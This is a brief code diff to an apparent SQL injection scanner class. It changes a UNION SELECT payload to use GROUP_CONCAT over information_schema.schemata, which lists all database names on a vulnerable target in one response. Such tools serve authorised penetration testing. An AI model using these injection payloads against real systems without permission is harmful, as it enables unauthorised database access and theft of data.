@@ -393,7 +393,8 @@ class SQLiScanner:
             
             for prefix in prefixes:
                 payload_parts = ['NULL'] * col_count
-                payload_parts[0] = 'schema_name'
+                # Use GROUP_CONCAT with unique separator
+                payload_parts[0] = "GROUP_CONCAT(schema_name SEPARATOR '|||')"
                 payload_str = ','.join(payload_parts)
                 
                 payload = f"{prefix} UNION SELECT {payload_str} FROM information_schema.schemata"
